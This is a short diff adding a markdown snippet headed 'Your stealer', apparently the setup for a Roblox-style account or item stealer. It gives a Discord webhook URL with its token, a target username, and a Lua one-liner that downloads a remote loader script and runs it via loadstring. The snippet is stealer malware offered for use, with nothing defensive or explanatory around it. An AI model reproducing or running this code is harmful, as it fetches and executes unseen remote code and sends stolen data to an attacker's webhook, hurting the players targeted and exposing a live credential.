@@ -1,0 +1,6 @@
+# Your stealer
+webhook: ``https://discord.com/api/webhooks/1405190210630844456/lxZYr2HXIgh8fydJVELbnUobJz6_QGR9kVRCezgeaHd4W9kn88zqKiWEqVla2rBdUxtG``
+usernames: ``xenopet5``
+```lua
+ID="8ed349fe-8870-4027-bbeb-15564a96f316";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()```
